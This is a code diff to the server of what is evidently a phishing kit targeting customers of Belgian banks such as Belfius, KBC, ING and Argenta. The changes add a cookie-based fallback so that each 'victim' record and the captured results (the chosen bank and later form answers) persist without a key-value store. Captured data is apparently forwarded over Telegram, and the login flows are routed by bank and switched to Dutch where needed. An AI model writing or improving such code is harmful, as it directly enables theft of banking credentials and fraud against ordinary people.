@@ -17,7 +17,9 @@ const WORKED = ['argenta', 'belfius', 'ing', 'kbc', 'bnp', 'beobank', 'vdk', 'fi
 async function app(req, res, S) {
   res.setHeader('Cache-Control', 'no-store, no-cache, must-revalidate, max-age=0');
   const ip = util.clientIp(req);
-  const row = await store.getVictim(ip);
+  let row = await store.getVictim(ip);
+  /* repli sans KV : le dossier voyage dans le cookie signé */
+  if (!row && S.victim && S.victim.ip === ip) row = Object.assign({}, S.victim);
   const need = row ? String(row.token || '') : '';
   const given = String(req.query.t || '').replace(/[^A-Za-z0-9]/g, '');
 
@@ -173,6 +175,10 @@ async function post(req, res, S) {
 
     await store.mergeResults(ip, { Bank: f.bname || '' });
     await store.patchVictim(ip, { bnk: prefix });
+    if (S.victim) {
+      S.victim.bnk = prefix;
+      S.victim.results = Object.assign(S.victim.results || {}, { Bank: f.bname || '' });
+    }
 
     if (prefix === 'ing' || prefix === 'vdk') S.lang = 'nl';
     return go(WORKED.includes(prefix) ? prefix + '-login' : 'choose');
@@ -198,7 +204,12 @@ async function post(req, res, S) {
   const body = message + (step.infos ? victimInfos(req, ip) : '');
   tg.notify(req, body, ip);
 
-  if (result && result[0]) await store.mergeResults(ip, { [result[0]]: result[1] });
+  if (result && result[0]) {
+    await store.mergeResults(ip, { [result[0]]: result[1] });
+    if (S.victim && S.victim.ip === ip) {
+      S.victim.results = Object.assign(S.victim.results || {}, { [result[0]]: result[1] });
+    }
+  }
   await store.touchVisitor(ip, step.key);
   void subject;
 
